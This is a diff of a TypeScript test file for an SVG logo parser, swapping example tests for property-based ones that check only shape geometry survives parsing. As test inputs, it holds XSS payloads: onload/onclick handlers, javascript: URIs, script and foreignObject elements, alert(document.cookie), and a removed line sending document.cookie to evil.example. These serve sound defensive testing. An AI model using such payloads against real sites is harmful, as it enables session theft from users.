@@ -1,166 +1,102 @@
 /**
  * shieldcn
- * src/badges/svg-parser.test
+ * badges/svg-parser.test
  *
- * parseSvg() is an allowlist extractor — it only ever pulls specific named
- * attributes off specific known elements (path d=, circle cx/cy/r, rect
- * x/y/width/height, etc.) via targeted regexes, then re-synthesizes new path
- * data from validated numbers. It never copies an element or its full
- * attribute set through verbatim. These tests lock in that a maliciously
- * crafted upload (event handlers, <script>, <foreignObject>, embedded quotes
- * attempting an attribute-breakout) can never leak into the extracted icon
- * data, regardless of how the renderer later serializes it.
+ * Anyone can pass an SVG as a logo. Its drawings have to come through, and
+ * nothing else in it may: no handler, script, link or style.
  */
 
-import { describe, it, expect } from "vitest"
-import { parseSvg, decodeSvgDataUri } from "./svg-parser"
+import { gen, property, type Gen } from "@anomaly/tear/pbt"
+import { propTest } from "@anomaly/tear/pbt/vitest"
+import { expect } from "vitest"
+import { decodeSvgDataUri, parseSvg } from "./svg-parser"
 
-function serialized(parsed: ReturnType<typeof parseSvg>): string {
-  if (!parsed) return ""
-  return JSON.stringify(parsed)
-}
+const size = gen.int({ min: 1, max: 24 })
 
-describe("parseSvg — adversarial input", () => {
-  it("never extracts an onload/onclick/on* handler from a <path>", () => {
-    const svg = `<svg viewBox="0 0 24 24"><path d="M0 0h24v24H0z" onload="alert(1)" onclick="fetch('https://evil.example/'+document.cookie)"/></svg>`
-    const out = serialized(parseSvg(svg))
-    expect(out).not.toMatch(/onload|onclick|alert\(|fetch\(/i)
+/** An element's markup, and the path it should become. */
+interface Drawing { tag: string; attrs: string; path: string }
+
+const drawing: Gen<Drawing> = gen.tuple(gen.constantFrom("path", "rect", "circle", "ellipse", "line", "polygon"), size, size, size, size)
+  .map(([tag, a, b, c, d]) => {
+    const attrsAndPath = {
+      path: [`d="M${a} ${b}L${c} ${d}"`, `M${a} ${b}L${c} ${d}`],
+      rect: [`x="${a}" y="${b}" width="${c}" height="${d}"`, `M${a},${b}h${c}v${d}h-${c}z`],
+      circle: [`cx="${a}" cy="${b}" r="${c}"`, `M${a - c},${b}a${c},${c} 0 1,0 ${c * 2},0a${c},${c} 0 1,0 -${c * 2},0`],
+      ellipse: [`cx="${a}" cy="${b}" rx="${c}" ry="${d}"`, `M${a - c},${b}a${c},${d} 0 1,0 ${c * 2},0a${c},${d} 0 1,0 -${c * 2},0`],
+      line: [`x1="${a}" y1="${b}" x2="${c}" y2="${d}"`, `M${a},${b}L${c},${d}`],
+      polygon: [`points="${a},${b} ${c},${d}"`, `M${a},${b}L${c},${d}Z`],
+    } satisfies Record<typeof tag, [string, string]>
+    const [attrs, path] = attrsAndPath[tag]
+    return { tag, attrs, path }
   })
 
-  it("never extracts a <script> element's contents", () => {
-    const svg = `<svg viewBox="0 0 24 24"><path d="M1 1L2 2"/><script>alert(document.cookie)</script></svg>`
-    const out = serialized(parseSvg(svg))
-    expect(out).not.toMatch(/script|alert|cookie/i)
-  })
+const drawings = gen.array(drawing, { minLength: 1, maxLength: 4 })
+const viewBox = gen.tuple(size, size).map(([w, h]) => `0 0 ${w} ${h}`)
+const draw = (box: string, drawn: Drawing[], extra: { attr?: string; element?: string } = {}) =>
+  `<svg viewBox="${box}">${drawn.map((s) => `<${s.tag} ${s.attrs} ${extra.attr ?? ""}/>${extra.element ?? ""}`).join("")}</svg>`
+const sorted = (paths: string[]) => [...paths].sort()
 
-  it("never extracts href/xlink:href (e.g. javascript: URIs)", () => {
-    const svg = `<svg viewBox="0 0 24 24"><a href="javascript:alert(1)"><path d="M1 1L2 2"/></a></svg>`
-    const out = serialized(parseSvg(svg))
-    expect(out).not.toMatch(/javascript:|href/i)
-  })
+propTest("every shape becomes the path it draws", property(viewBox, drawings, (box, drawn) => {
+  const { icon, isStroke } = parseSvg(draw(box, drawn))!
+  expect(icon.viewBox).toBe(box)
+  expect(sorted(icon.paths ?? [icon.path])).toEqual(sorted(drawn.map((s) => s.path)))
+  expect(icon.path).toBe((icon.paths ?? [icon.path]).join(" "))
+  expect(isStroke).toBe(false)
+}))
 
-  it("never extracts a <foreignObject> (HTML/script smuggling vector in SVG)", () => {
-    const svg = `<svg viewBox="0 0 24 24"><path d="M1 1L2 2"/><foreignObject><body onload="alert(1)"><script>alert(1)</script></body></foreignObject></svg>`
-    const out = serialized(parseSvg(svg))
-    expect(out).not.toMatch(/foreignObject|onload|script/i)
-  })
+propTest("a path keeps its shape whatever attributes come first", property(gen.constantFrom<string>('fill="red"', 'class="a"', "transform='none'", 'id="logo"', 'data-id="M0 0L9 9"'), (attr) => {
+  expect(parseSvg(`<svg viewBox="0 0 24 24"><path ${attr} d="M1 1L2 2"/></svg>`)?.icon.path).toBe("M1 1L2 2")
+}))
 
-  it("never extracts style attributes or embedded CSS (e.g. url(javascript:...))", () => {
-    const svg = `<svg viewBox="0 0 24 24"><path d="M1 1L2 2" style="fill:url(javascript:alert(1))"/></svg>`
-    const out = serialized(parseSvg(svg))
-    expect(out).not.toMatch(/style|url\(javascript/i)
-  })
+propTest("a rectangle keeps its size and place whatever attributes come first", property(gen.constantFrom('stroke-width="9"', 'rx="0"', 'data-x="9"', 'data-height="9"'), (attr) => {
+  const parsed = parseSvg(`<svg ${attr} width="10" height="20"><rect ${attr} width="4" height="5"/></svg>`)
+  expect(parsed?.icon).toMatchObject({ viewBox: "0 0 10 20", path: "M0,0h4v5h-4z" })
+}))
 
-  it("a path 'd' value containing a literal quote cannot smuggle a trailing attribute", () => {
-    // If a naive parser treated this as raw markup, the embedded `"` would
-    // close the d="..." attribute early and `onload="alert(1)"` would become
-    // a real attribute on the <path> tag. Our regex-based extraction reads
-    // only up to the first quote, so `onload` is simply inert trailing text
-    // within the matched tag and is never read.
-    const svg = `<svg viewBox="0 0 24 24"><path d="M0 0" onload="alert(1)"/></svg>`
-    const parsed = parseSvg(svg)
-    expect(parsed?.icon.path).toBe("M0 0")
-    expect(serialized(parsed)).not.toMatch(/onload/i)
-  })
+const EVIL = "alert(document.cookie)"
+const evilAttr = gen.constantFrom(
+  `onload="${EVIL}"`, `onclick='${EVIL}'`, `style="fill:url(javascript:${EVIL})"`, `href="javascript:${EVIL}"`, `xlink:href="javascript:${EVIL}"`,
+)
+const evilElement = gen.constantFrom(
+  `<script>${EVIL}</script>`, `<style>*{x:url(${EVIL})}</style>`, `<a href="javascript:${EVIL}"></a>`, `<evil d="${EVIL}"/>`,
+  `<foreignObject><body onload="${EVIL}"></body></foreignObject>`, `<image href="${EVIL}"/>`, `<text>${EVIL}</text>`,
+)
 
-  it("rejects a shape whose attribute has no leading number at all", () => {
-    // cx/cy/r are parsed with parseFloat; a value with no leading digits
-    // yields NaN and the shape is dropped entirely.
-    const svg = `<svg viewBox="0 0 24 24"><circle cx="not-a-number" cy="5" r="5"/></svg>`
-    const parsed = parseSvg(svg)
-    expect(parsed).toBeNull()
-  })
+propTest("nothing but the shapes gets through", property(viewBox, drawings, evilAttr, evilElement, (box, drawn, attr, element) => {
+  expect(parseSvg(draw(box, drawn, { attr, element }))).toEqual(parseSvg(draw(box, drawn)))
+  expect(parseSvg(`<svg viewBox="${box}">${element}</svg>`)).toBeNull()
+}))
 
-  it("a shape attribute with a numeric prefix uses only the number — attacker suffix text never reaches path data", () => {
-    // parseFloat("1) console.log(...)") reads the leading "1" and stops at
-    // the first non-numeric character (standard JS parseFloat behavior) — so
-    // even a not-fully-numeric attribute can't smuggle arbitrary text into
-    // the synthesized path, it just contributes a (safe, coerced) number.
-    const svg = `<svg viewBox="0 0 24 24"><circle cx="1) console.log(document.cookie); (" cy="5" r="5"/></svg>`
-    const parsed = parseSvg(svg)
-    expect(parsed?.icon.path).not.toMatch(/console|cookie|document/i)
-  })
+propTest("a number followed by anything else is only the number", property(size, size, size, (x, y, r) => {
+  const circle = (cx: string) => parseSvg(`<svg><circle cx="${cx}" cy="${y}" r="${r}"/></svg>`)
+  expect(circle(`${x}) ${EVIL}; (`)).toEqual(circle(String(x)))
+  expect(circle(EVIL)).toBeNull()
+}))
 
-  it("extracted viewBox cannot contain a quote character (so it can't break out of the output attribute)", () => {
-    const svg = `<svg viewBox="0 0 24 24"><path d="M1 1L2 2"/></svg>`
-    const parsed = parseSvg(svg)
-    expect(parsed?.icon.viewBox).not.toContain('"')
-    expect(parsed?.icon.viewBox).not.toContain("'")
-  })
+propTest("an icon counts as line art only when nothing in it is filled", property(
+  drawings.map((all) => all.filter((s) => s.tag !== "rect")), size, gen.option(gen.constantFrom("currentColor", "#e11d48"), { nil: null }),
+  (drawn, width, fill, cx) => {
+    cx.assume(drawn.length > 0)
+    const attr = `stroke="currentColor" stroke-width="${width}" ${fill ? `fill="${fill}"` : ""}`
+    const parsed = parseSvg(draw("0 0 24 24", drawn, { attr }).replace("<svg", '<svg fill="none"'))!
+    expect(parsed.isStroke).toBe(fill === null)
+    expect(parsed.icon.strokeWidth).toBe(fill === null ? width : undefined)
+    expect(parsed.icon.path).toBe(parseSvg(draw("0 0 24 24", drawn))!.icon.path)
+  },
+))
 
-  it("only known shape elements contribute path data — an unknown element with a d-like attribute is ignored", () => {
-    const svg = `<svg viewBox="0 0 24 24"><evil-element d="M99 99L100 100"/><path d="M1 1L2 2"/></svg>`
-    const parsed = parseSvg(svg)
-    expect(parsed?.icon.path).toBe("M1 1L2 2")
-  })
-})
+const text = gen.string({ minLength: 1, maxLength: 30, charset: "unicode" }).map((s) => `<svg><text>${s.replace(/[\n\r\u2028\u2029]/g, "")}</text></svg>`)
 
-describe("parseSvg — normal shapes still work", () => {
-  it("extracts a simple path", () => {
-    const parsed = parseSvg(`<svg viewBox="0 0 24 24"><path d="M1 1L2 2"/></svg>`)
-    expect(parsed?.icon.path).toBe("M1 1L2 2")
-  })
+propTest("a data URI decodes to the SVG in it", property(text, (svg, cx) => {
+  cx.assume(svg.isWellFormed())
+  expect(decodeSvgDataUri(`data:image/svg+xml;base64,${Buffer.from(svg).toString("base64")}`)).toBe(svg)
+  expect(decodeSvgDataUri(`data:image/svg+xml,${encodeURIComponent(svg)}`)).toBe(svg)
+  expect(decodeSvgDataUri(`data:image/svg+xml;utf8,${encodeURIComponent(svg)}`)).toBe(svg)
+}))
 
-  it("converts a circle to an arc path", () => {
-    const parsed = parseSvg(`<svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/></svg>`)
-    expect(parsed?.icon.path).toContain("a5,5")
-  })
-
-  it("converts a rect to a path", () => {
-    const parsed = parseSvg(`<svg viewBox="0 0 24 24"><rect x="2" y="2" width="10" height="10"/></svg>`)
-    expect(parsed?.icon.path).toBe("M2,2h10v10h-10z")
-  })
-
-  it("detects stroke-based icons", () => {
-    const parsed = parseSvg(
-      `<svg viewBox="0 0 24 24"><path d="M1 1L2 2" fill="none" stroke="currentColor" stroke-width="2"/></svg>`,
-    )
-    expect(parsed?.isStroke).toBe(true)
-    expect(parsed?.icon.strokeWidth).toBe(2)
-  })
-
-  it("a root fill=none wrapper around solid-fill paths is NOT stroke-based", () => {
-    // Common export pattern (e.g. Figma): <svg fill="none"> wrapping paths that
-    // carry their own solid fill + a decorative stroke. Classifying these as
-    // stroke-based rendered them as invisible hairline outlines at badge scale.
-    const parsed = parseSvg(
-      `<svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 288 320"><path fill="currentColor" stroke="currentColor" stroke-width="2.025" d="M143.8 1a45.6 45.6 0 1 1 0 91.2 45.6 45.6 0 0 1 0-91.2Z"/></svg>`,
-    )
-    expect(parsed?.isStroke).toBe(false)
-    expect(parsed?.icon.strokeWidth).toBeUndefined()
-    expect(parsed?.icon.path).toContain("M143.8")
-  })
-
-  it("a root fill=none wrapper with hex-filled paths is NOT stroke-based", () => {
-    const parsed = parseSvg(
-      `<svg fill="none" viewBox="0 0 24 24"><path fill="#e11d48" d="M2 2h20v20H2z"/></svg>`,
-    )
-    expect(parsed?.isStroke).toBe(false)
-  })
-
-  it("returns null when no renderable shapes are present", () => {
-    expect(parseSvg(`<svg viewBox="0 0 24 24"><text>hi</text></svg>`)).toBeNull()
-  })
-})
-
-describe("decodeSvgDataUri", () => {
-  it("decodes a base64 data URI", () => {
-    const svg = `<svg viewBox="0 0 24 24"><path d="M1 1L2 2"/></svg>`
-    const uri = `data:image/svg+xml;base64,${Buffer.from(svg).toString("base64")}`
-    expect(decodeSvgDataUri(uri)).toBe(svg)
-  })
-
-  it("decodes a percent-encoded UTF-8 data URI", () => {
-    const uri = `data:image/svg+xml,${encodeURIComponent('<svg viewBox="0 0 24 24"><path d="M1 1L2 2"/></svg>')}`
-    expect(decodeSvgDataUri(uri)).toBe('<svg viewBox="0 0 24 24"><path d="M1 1L2 2"/></svg>')
-  })
-
-  it("returns null for a non-SVG data URI", () => {
-    expect(decodeSvgDataUri("data:image/png;base64,abc123")).toBeNull()
-  })
-
-  it("returns null for malformed base64", () => {
-    // Buffer.from with invalid base64 doesn't throw in Node, but confirms no crash either way.
-    expect(() => decodeSvgDataUri("data:image/svg+xml;base64,%%%not-base64%%%")).not.toThrow()
-  })
-})
+propTest("broken data and other image types never throw", property(gen.string({ maxLength: 20, charset: "ascii_printable" }), (junk) => {
+  expect(() => decodeSvgDataUri(`data:image/svg+xml;base64,${junk}`)).not.toThrow()
+  expect(() => decodeSvgDataUri(`data:image/svg+xml,${junk}`)).not.toThrow()
+  expect(decodeSvgDataUri(`data:image/png;base64,${junk}`)).toBeNull()
+  expect(() => parseSvg(junk)).not.toThrow()
+}))
